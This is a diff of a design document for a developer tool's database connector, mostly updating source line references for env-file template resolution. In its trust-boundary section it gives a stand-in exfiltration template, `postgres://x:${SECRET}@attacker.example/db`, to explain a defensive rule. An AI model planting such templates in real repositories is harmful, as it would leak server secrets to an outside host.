@@ -8,7 +8,7 @@ tags:
   - sqlite
   - env
   - dotenv
-timestamp: 2026-11-28T17:12:48Z
+timestamp: 2026-12-01T12:00:00Z
 resource: internal/envfile/envfile.go; internal/dbconnect/expand.go; internal/config/db_connections.go; internal/server/dbconnect_env.go; internal/server/handler_dbconnect.go; internal/server/handler_db.go; web/src/components/Layout/DBPanel.tsx
 ---
 # DB Environment Templates
@@ -127,7 +127,7 @@ Two lookups exist. They differ in one thing: whether the process environment tak
 - **Global connections** (saved in `ocodeconfig.json`) and **SQLite paths**: `dbEnvLookup` (`dbconnect_env.go:36`), with the precedence above.
 - **Project connections** (a name defined in the project's `.ocode/db.json`): `dbFileEnvLookup` (`dbconnect_env.go:53`). With no env file selected, values come from `.env` and then `.env.local` only, and a key they do not define stays unset even when the server exports it. With an env file selected, it reads that file exactly as `dbEnvLookup` does.
 
-A name is a project connection whenever `db.json` defines it, including a name the global list also holds: the project entry wins the merge (`handler_dbconnect.go:848-853`, `:947-951`). The reason is the trust boundary. The repository chooses the template, so a cloned repo could ship `postgres://x:${SECRET}@attacker.example/db`, and unlocking it would send a server secret to that host as the password. The rule covers the URL template. A tunnel's `${VAR}` fields read the named env file only, for every connection (`dbTunnelEnvLookup`, `dbconnect_env.go:145`).
+A name is a project connection whenever `db.json` defines it, including a name the global list also holds: the project entry wins the merge (`handler_dbconnect.go:1080-1085`, `:947-951`). The reason is the trust boundary. The repository chooses the template, so a cloned repo could ship `postgres://x:${SECRET}@attacker.example/db`, and unlocking it would send a server secret to that host as the password. The rule covers the URL template. A tunnel's `${VAR}` fields read the named env file only, for every connection (`dbTunnelEnvLookup`, `dbconnect_env.go:145`).
 
 ## Selecting one dotenv file per connection (`env_file`)
 
@@ -164,12 +164,12 @@ connection never consults the process environment; its lookup is described in §
 
 The same `env_file` selection governs a connection's SSH tunnel descriptor. Its `${VAR}` fields read the named file only, through `dbTunnelEnvLookup` (`dbconnect_env.go:145`), which resolves nothing when no file is selected (`dbTunnelNeedsEnvFileMsg`). The process environment is never consulted for a tunnel, whichever lookup the URL uses. With a selected file, the URL template (`dbResolveTemplateWithLookup`, `dbconnect_env.go:170`) and the tunnel read the same file.
 
-Add-time rules (`HandleDBConnectAdd`, `handler_dbconnect.go:528`, `:549-553`): the name is
+Add-time rules (`dbBuildConnection`, `handler_dbconnect.go:652`, shared with `HandleDBConnectAdd` and the Update edit): the name is
 normalised with `envfile.NormalizeName` and a bad one is a 400. A non-empty
 `env_file` is refused unless the URL is a template or the tunnel uses `${VAR}`,
 because on a literal connection it would be silently ignored. `AddDBConnection`
 normalises the name again before it saves (`normalizeDBEnvFile`,
-`internal/config/db_connections.go:277`).
+`internal/config/db_connections.go:316`).
 
 Forward-compatibility: `env_file` is mirrored under the top-level `db_env_files`
 key (see below) and, for project connections, in the `.ocode/db-env-files.json`
@@ -194,8 +194,8 @@ so the password cannot leak through the message). A dotenv load failure is wrapp
 first (`dbconnect_env.go:180`), so that path names a path and line rather than a
 variable.
 
-`HandleDBConnectUnlock` (`handler_dbconnect.go:811`) applies this per project:
-`project_path` names the project (`handler_dbconnect.go:876`
+`HandleDBConnectUnlock` (`handler_dbconnect.go:1043`) applies this per project:
+`project_path` names the project (`handler_dbconnect.go:1108`
 `h.dbUnlockProjectRoot(req.ProjectPath, req.SessionID)`). `dbUnlockProjectRoot`
 (`handler_dbconnect.go:215`) resolves the path through `dbProjectRootFor`
 (`handler_dbconnect.go:243`): it first tries the allowlist check
@@ -214,15 +214,15 @@ fallback for callers that predate the project-scoped panel
 session registry's recorded root (server-side state, never client input) as the
 trust boundary.
 
-**A project connection reads only the project's files.** The unlock flow records each name the project's `.ocode/db.json` defines (`projectNames`, `handler_dbconnect.go:848-853`). For such a connection the URL template resolves through `dbFileEnvLookup` (`handler_dbconnect.go:947-951`): `.env` and `.env.local`, or the named file, never the process environment. A global connection of the same name is shadowed by the project entry, so the rule applies to it too. Every other connection uses `dbEnvLookup`. The reason is the trust boundary: the repository chooses the template, so it must not reach a server secret (see § Security properties).
+**A project connection reads only the project's files.** The unlock flow records each name the project's `.ocode/db.json` defines (`projectNames`, `handler_dbconnect.go:1080-1085`). For such a connection the URL template resolves through `dbFileEnvLookup` (`handler_dbconnect.go:1179-1183`): `.env` and `.env.local`, or the named file, never the process environment. A global connection of the same name is shadowed by the project entry, so the rule applies to it too. Every other connection uses `dbEnvLookup`. The reason is the trust boundary: the repository chooses the template, so it must not reach a server secret (see § Security properties).
 
 **A template needs a project.** With neither `project_path` nor a resolvable
 `session_id`, a template is reported as failed and is NEVER resolved from the
-server's own process environment (`handler_dbconnect.go:963-970`). That fallback was
+server's own process environment (`handler_dbconnect.go:1195-1202`). That fallback was
 removed because a remote project would otherwise connect — and allow writes — to a
 local database exported in the server's shell.
 
-Every saved connection is iterated once (`handler_dbconnect.go:902`): if
+Every saved connection is iterated once (`handler_dbconnect.go:1134`): if
 `c.EnvTemplate != ""` it is resolved against that project; if `c.EncryptedURL != ""`
 it is opened with the master password. The password is **optional for the
 environment flow**: with no password, only the template connections are granted and
@@ -236,46 +236,46 @@ opened once, before the per-connection checks (a tunnel `${VAR}` field with no
 `env_file`, and a selected `env_file` that is missing). Those checks fail only their
 own connection, so a wrong master password is a 401 for the whole unlock even when
 the same connection would also fail them. The opened URL is kept for the grant, so
-no envelope is decrypted twice (`handler_dbconnect.go:913-922`, `:952-961`,
+no envelope is decrypted twice (`handler_dbconnect.go:1145-1154`, `:952-961`,
 `:984`). Pinned by `TestDBConnectUnlockWrongPasswordBeatsMissingEnvFileCheck`
 (`internal/server/dbconnect_envfile_test.go`).
 
 Failures are **per connection**: a template that does not resolve is recorded in
 the response's `failed` array and the others are still granted
-(`handler_dbconnect.go:973-979`). An obsolete `${ANALYTICS_URL}` therefore no longer
+(`handler_dbconnect.go:1205-1211`). An obsolete `${ANALYTICS_URL}` therefore no longer
 blocks unlocking a sealed connection with the correct password. An unlock that
-grants nothing is a 400 (`handler_dbconnect.go:1034`); when there are
+grants nothing is a 400 (`handler_dbconnect.go:1266`); when there are
 per-connection failures the message is `connection <name>: <error>` for the first
-one (`handler_dbconnect.go:1037`), so an unreadable `.env` surfaces there as
+one (`handler_dbconnect.go:1269`), so an unreadable `.env` surfaces there as
 `connection <name>: cannot read the project's env files: …`. The grant holds the plaintext
 URLs in memory only (`handler.go:315` "dbGrants holds the plaintext URLs"), keyed by
-surface id (`db-panel:<host>:<projectPath>:<per-mount id>` in `DBPanel.tsx:111`). The
-password-less flow MERGES into the surface grant (`handler_dbconnect.go:1046`); a
-password unlock replaces it (`handler_dbconnect.go:1048`), so loading an environment connection never
+surface id (`db-panel:<host>:<projectPath>:<per-mount id>` in `DBPanel.tsx:137`). The
+password-less flow MERGES into the surface grant (`handler_dbconnect.go:1278`); a
+password unlock replaces it (`handler_dbconnect.go:1280`), so loading an environment connection never
 revokes a sealed connection the user already unlocked.
 
 The grant is bounded: a surface idle for 30 minutes (or beyond 64 remembered
 surfaces) is retired with its pooled handle, and the client-supplied surface is
 length-bounded (256). A template that stops resolving now LOSES its grant and
 pool: the password-less unlock drops it from the surface before the "nothing
-unlocked" 400 (`handler_dbconnect.go:1031`, on `staleNames`), so a later query cannot
+unlocked" 400 (`handler_dbconnect.go:1263`, on `staleNames`), so a later query cannot
 keep hitting the old database. `project_path` is resolved and validated only when at least one saved connection
 needs a project (`dbConnectionNeedsProject`, `dbconnect_tunnel_env.go:33`: a
 template, a non-empty `env_file`, or a tunnel with `${VAR}` fields;
-`handler_dbconnect.go:869-876`), so a sealed-only unlock works even when the
+`handler_dbconnect.go:1101-1108`), so a sealed-only unlock works even when the
 project directory has moved.
 
-`HandleDBConnectAdd` (`handler_dbconnect.go:509`) stores the connection. The URL
+`HandleDBConnectAdd` (`handler_dbconnect.go:550`) stores the connection. The URL
 field (`req.URL`) is examined with `dbconnect.IsTemplate(req.URL)`
-(`handler_dbconnect.go:540`): a template is saved as `EnvTemplate` in the clear
-(`handler_dbconnect.go:650`); a literal URL is sealed (`dbconnect.SealURL`) and
+(`handler_dbconnect.go:663`): a template is saved as `EnvTemplate` in the clear
+(`handler_dbconnect.go:762`); a literal URL is sealed (`dbconnect.SealURL`) and
 saved as `EncryptedURL`. The master password is **required only for a literal
-URL** (`handler_dbconnect.go:537-540`): a template has no secret to encrypt, so the
+URL** (`handler_dbconnect.go:660-663`): a template has no secret to encrypt, so the
 add request may omit it and the existing `dbCheckMasterPassword` check is skipped
 for the template. A literal URL with no password is a 400.
 
 A template that ALSO carries a literal password is refused
-(`handler_dbconnect.go:556`, `dbconnect.TemplateHasLiteralSecret`): a template is
+(`handler_dbconnect.go:677`, `dbconnect.TemplateHasLiteralSecret`): a template is
 stored in the clear, so `postgres://app:hunter2@host/db?sslmode=${SM}` would put
 `hunter2` in `ocodeconfig.json` unencrypted. The password (and any
 `password`/`sslpassword` query value) must consist of references only
@@ -291,7 +291,7 @@ Exactly one of the two fields must be set (`internal/config/db_connections.go:24
 plaintext URL.
 
 `HandleDBConnectList` (`handler_dbconnect.go:428`) returns `FromEnv: c.EnvTemplate != ""`
-(`handler_dbconnect.go:469`) — the "env" badge in the UI — and `Unlocked` from the
+(`handler_dbconnect.go:472`) — the "env" badge in the UI — and `Unlocked` from the
 grant. The template itself (`EnvTemplate`) is **not** returned: it names variables,
 but the resolved URL is a credential and stays on the server (`handler_dbconnect.go:444`
 `FromEnv` doc comment).
@@ -331,20 +331,20 @@ containment + write-guard pipeline.
 
 ## Env file listing (`GET /api/dbconnect/env-files`)
 
-The env file picker reads `GET /api/dbconnect/env-files?project_path=<root>`. The route is in `server.go:530`, and the handler is `HandleDBConnectEnvFiles` (`handler_dbconnect.go:481`). It returns `{"files": [...]}`: the sorted basenames of the non-directory entries in the project root whose names `envfile.NormalizeName` accepts exactly, that is `.env` and `.env.<suffix>` with a suffix of letters, digits, `-` and `_` in dot-separated segments (`.env.production.local`) (`envfile.List`, `internal/envfile/envfile.go:300`). A directory named `.env.d`, and names such as `.envrc`, `env` and `.env.`, are left out. `List` also omits a symlink whose target resolves outside the root (and one that is not a regular file), so the picker never offers an entry the loader would refuse. Only names are returned, never contents. The list is not paginated: a project root holds a handful of env files.
+The env file picker reads `GET /api/dbconnect/env-files?project_path=<root>`. The route is in `server.go:530`, and the handler is `HandleDBConnectEnvFiles` (`handler_dbconnect.go:522`). It returns `{"files": [...]}`: the sorted basenames of the non-directory entries in the project root whose names `envfile.NormalizeName` accepts exactly, that is `.env` and `.env.<suffix>` with a suffix of letters, digits, `-` and `_` in dot-separated segments (`.env.production.local`) (`envfile.List`, `internal/envfile/envfile.go:300`). A directory named `.env.d`, and names such as `.envrc`, `env` and `.env.`, are left out. `List` also omits a symlink whose target resolves outside the root (and one that is not a regular file), so the picker never offers an entry the loader would refuse. Only names are returned, never contents. The list is not paginated: a project root holds a handful of env files.
 
 `project_path` is validated with `dbProjectRootFor`, as on every project-scoped route. A missing value, or a path that is not an allowed root, is a 400. A directory that cannot be listed is a 500 (`could not list the project's env files`). `.env` appears as its own choice: selecting it reads `.env` alone, file-authoritative, not the default `.env` + `.env.local` pair.
 
 ## Security properties
 
 - The resolved URL is never persisted (`dbconnect_env.go:162`), never returned
-  (`handler_dbconnect.go:469` `FromEnv` — only the boolean flag), never logged
+  (`handler_dbconnect.go:472` `FromEnv` — only the boolean flag), never logged
   (`dbconnect_env.go:162`; `ParseURL` never quotes the input), and never appears in
   an error message (`expand.go:63` names the variable, not a value; `dbconnect_env.go:186`
   validates the expanded URL with `ParseURL`, whose errors never include the URL).
 - A missing `.env` is not an error. A malformed `.env` is logged without values, and the load error is surfaced as `cannot read the project's env files: …` rather than a phantom missing variable (`dbconnect_env.go:180`). A global connection with no env file still consults the process environment, and a project connection never does. It never silently resolves to a different URL.
 - A sealed connection still requires the master password (`dbCheckMasterPassword`,
-  `handler_dbconnect.go:713`). A template does NOT: it stores no secret, so requiring
+  `handler_dbconnect.go:945`). A template does NOT: it stores no secret, so requiring
   a password would only re-gate a value the project's own `.env` already exposes.
   The password-less unlock can therefore grant templates only; sealed connections
   stay locked (or open only when the correct password is supplied). **The master
@@ -418,7 +418,7 @@ The separate map is **authoritative** (`db_connections.go:222` `reconcileDBEnvTe
   (`reconcileDBEnvTemplates`). A connection whose `env_template` was stripped by
   an older binary is restored here. Only a connection with no `url` takes a template: a map entry under the name of a literal connection is stale (its connection was deleted by an older binary) and is ignored. A malformed map is logged and left on disk, and a save never deletes it because it failed to parse.
 - **On save** (`ocodeconfig.go:3327` `dbEnvTemplatesCanonical`): the canonical
-  map is rebuilt from the connections (`dbConnectionTemplates`, `db_connections.go:317`)
+  map is rebuilt from the connections (`dbConnectionTemplates`, `db_connections.go:370`)
   and written AFTER the `Extra` loop (`ocodeconfig.go:3481`), so the canonical
   value always wins over any stale `Extra` copy (`ocodeconfig.go:3325` comment).
 - When no template connection remains (`ocodeconfig.go:3495` `delete`): the key
@@ -545,9 +545,9 @@ A failed sidecar write cannot resurrect a cleared selection on the next load
 The DB connector is a **project-level top tab** (beside Assets in `TopTabs.tsx`),
 not a session sub-tab: its environment-backed connections resolve against the
 active project, so it must not be tied to one chat session. `DBPanel`
-(`DBPanel.tsx:55` `newDbPanelSurfaceID`) uses
+(`DBPanel.tsx:69` `newDbPanelSurfaceID`) uses
 `surface = db-panel:<host>:<projectPath>:<document tag>-<counter>`
-(`DBPanel.tsx:111`). The id is now unique per browser document AND per mount: the
+(`DBPanel.tsx:137`). The id is now unique per browser document AND per mount: the
 document tag is a per-document random (8 hex chars) and the counter is per mount.
 A plain module counter was NOT enough — module scope is per document, so every
 browser window restarted at 1 and two windows on one project collided on `p1`,
@@ -556,8 +556,8 @@ was a real bug found in review. `App.tsx` also keys the panel by `host:path` and
 mounts it only for projects whose DB tab was actually visited.
 
 An environment-backed connection (`fromEnv`) gets a **"Load from .env"** action
-with no password field (`DBPanel.tsx:653`): the unlock call sends the empty
-password plus `project_path` (`DBPanel.tsx:331`), and the server grants only the
+with no password field (`DBPanel.tsx:849`): the unlock call sends the empty
+password plus `project_path` (`DBPanel.tsx:411`), and the server grants only the
 template connections. The button carries `aria-busy` while loading. A remote
 project gets the same action. Its calls go through `/api/remote/<host>/api/dbconnect/*`
 with `X-Ocode-Project` set (`DBConnectTarget` in `web/src/api/client.ts`), so the host's
@@ -565,17 +565,17 @@ own server resolves the template against the host's `.env`, and owns the saved
 connections, unlock grants and pools. A `${DATABASE_URL}` of `localhost` therefore
 means the host's database. The host must run a version with the dbconnect routes. A
 sealed connection keeps the master-password form. The add form mirrors the rule:
-`isEnvTemplateURL` (`web/src/lib/dbConnectTemplate.ts:9`, imported as `isEnvTemplate` at `DBPanel.tsx:21`) matches the server's rule for a braced reference, `${[A-Za-z_][A-Za-z0-9_]*}`. It disables the password field (`DBPanel.tsx:1135`), and a template does not need one to save (`DBPanel.tsx:497`). The connection picker shows the `from_env` flag
-(`DBPanel.tsx:521`) and a tooltip explaining it. A partial unlock lists the failed
-connections in a warning (`DBPanel.tsx:531`). A failed connection-list load shows the
-error and a Retry instead of an endless spinner (the alert at `DBPanel.tsx:460`; the Retry button at `DBPanel.tsx:466`).
+`isEnvTemplateURL` (`web/src/lib/dbConnectTemplate.ts:9`, imported as `isEnvTemplate` at `DBPanel.tsx:34`) matches the server's rule for a braced reference, `${[A-Za-z_][A-Za-z0-9_]*}`. It disables the password field (`DBPanel.tsx:1352`), and a template does not need one to save (`DBPanel.tsx:629`). The connection picker shows the `from_env` flag
+(`DBPanel.tsx:688`) and a tooltip explaining it. A partial unlock lists the failed
+connections in a warning (`DBPanel.tsx:699`). A failed connection-list load shows the
+error and a Retry instead of an endless spinner (the alert at `DBPanel.tsx:592`; the Retry button at `DBPanel.tsx:598`).
 
-The panel is no longer mounted when there is no active project (`web/src/App.tsx:2207` shows the empty state): it renders "Select
+The panel is no longer mounted when there is no active project (`web/src/App.tsx:2208` shows the empty state): it renders "Select
 a project to use the database connector." instead. The add form saves an env URL for
 a remote project too; it is resolved on the host when the connection is loaded.
 
-**Env file and tunnel rules in the form.** The `Env file (optional)` control is a picker, `EnvFileSelect` (`DBPanel.tsx:926`). Its first option, "Default (.env + .env.local)", sends no `env_file`. The other options are the files that `GET /api/dbconnect/env-files` lists for the project, and a stored name the project no longer lists stays visible. The picker appears only for a template URL, and only a template URL sends `env_file` (`DBPanel.tsx:399`). A failed list load shows inline (`Could not load env files`), with no free-text fallback. Without a project the picker is disabled. An existing connection's env file cannot be edited: remove the connection and add it again.
+**Env file and tunnel rules in the form.** The `Env file (optional)` control is a picker, `EnvFileSelect` (`DBPanel.tsx:1130`). Its first option, "Default (.env + .env.local)", sends no `env_file`. The other options are the files that `GET /api/dbconnect/env-files` lists for the project, and a stored name the project no longer lists stays visible. The picker appears only for a template URL, and only a template URL sends `env_file` (`DBPanel.tsx:465` for Add, `DBPanel.tsx:521` for Edit). A failed list load shows inline (`Could not load env files`), with no free-text fallback. Without a project the picker is disabled. Edit (see `docs/concepts/db-connector.md`, "DBPanel") can change an existing connection's env file, with the same picker.
 
-The help text under the picker (`DBPanel.tsx:1118`) says that a selected file is authoritative: its values win over the server environment, and a missing key stays unset. The URL help (`DBPanel.tsx:1102`) says that connections saved to the project read only the project's env files, and that global connections read the server environment first unless an env file is selected. A literal URL with a `${VAR}` tunnel field is blocked inline, and Save stays disabled (`tunnelEnvWithLiteralURL`, `DBPanel.tsx:89`; the message at `DBPanel.tsx:1200`). A template with a `${VAR}` tunnel field and no env file shows the client-side message `SSH tunnel fields that use ${VAR} need an env file` (`DBPanel.tsx:65`, rendered at `DBPanel.tsx:1114`).
+The help text under the picker (`DBPanel.tsx:1335`) says that a selected file is authoritative: its values win over the server environment, and a missing key stays unset. The URL help (`DBPanel.tsx:1317`) says that connections saved to the project read only the project's env files, and that global connections read the server environment first unless an env file is selected. A literal URL with a `${VAR}` tunnel field is blocked inline, and Save stays disabled (`tunnelEnvWithLiteralURL`, `DBPanel.tsx:107`; the message at `DBPanel.tsx:1417`). A template with a `${VAR}` tunnel field and no env file shows the client-side message `SSH tunnel fields that use ${VAR} need an env file` (`DBPanel.tsx:79`, rendered at `DBPanel.tsx:1331`).
 
 Tests: `DBPanel.test.tsx` (31 cases, including the password-less environment flow, including on a remote project, where the unlock and table reads must go to the host; partial failures; retry; and it also asserts that the GRANTED connection actually loads its tables), `DBPanel.env.test.tsx` (the env-file picker and the env-file and tunnel-conflict rules), `web/src/api/client.dbConnect.test.ts` (wire mapping: `from_env` -> `fromEnv`, `project_path`, null normalisation) and `web/src/App.dbTab.test.tsx` (no mount before the tab is opened, mount path, project-switch remount, no-project empty state). On the Go side, `internal/server/dbconnect_project_env_test.go` covers the project-connection unlock (`TestDBUnlockProjectConnectionNeverReadsProcessEnv` among them), and `internal/envfile/envfile_test.go` covers `List` (`TestList*`) and the symlink-containment guards (`TestLoadNamedRefusesSymlinkOutsideRoot`, `TestLoadRefusesSymlinkOutsideRoot`, `TestLoadNamedAllowsSymlinkInsideRoot`, `TestListOmitsSymlinkOutsideRoot`). Pointing project connections back at `dbEnvLookup` fails three of the unlock tests.
